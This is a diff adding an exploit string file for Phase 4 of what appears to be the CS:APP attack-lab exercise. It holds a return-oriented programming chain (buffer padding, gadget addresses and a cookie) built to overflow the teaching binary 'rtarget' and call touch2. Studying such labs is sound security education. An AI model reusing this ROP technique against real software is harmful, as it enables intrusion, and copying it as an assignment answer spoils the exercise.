@@ -1,0 +1,24 @@
+/* Phase 4: ROP attack on rtarget to call touch2 with cookie */
+/* Cookie: 0x59b997fa */
+/* Gadget 1 (popq %rax; nop; ret): 0x555555555cdf */
+/* Gadget 2 (movq %rax, %rdi; ret): 0x555555555cb5 */
+/* touch2: 0x555555555b3e */
+
+/* 40 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1 address: popq %rax; nop; ret */
+df 5c 55 55 55 55 00 00
+
+/* Cookie value (will be popped into %rax) */
+fa 97 b9 59 00 00 00 00
+
+/* Gadget 2 address: movq %rax, %rdi; ret */
+b5 5c 55 55 55 55 00 00
+
+/* touch2 address */
+3e 5b 55 55 55 55 00 00
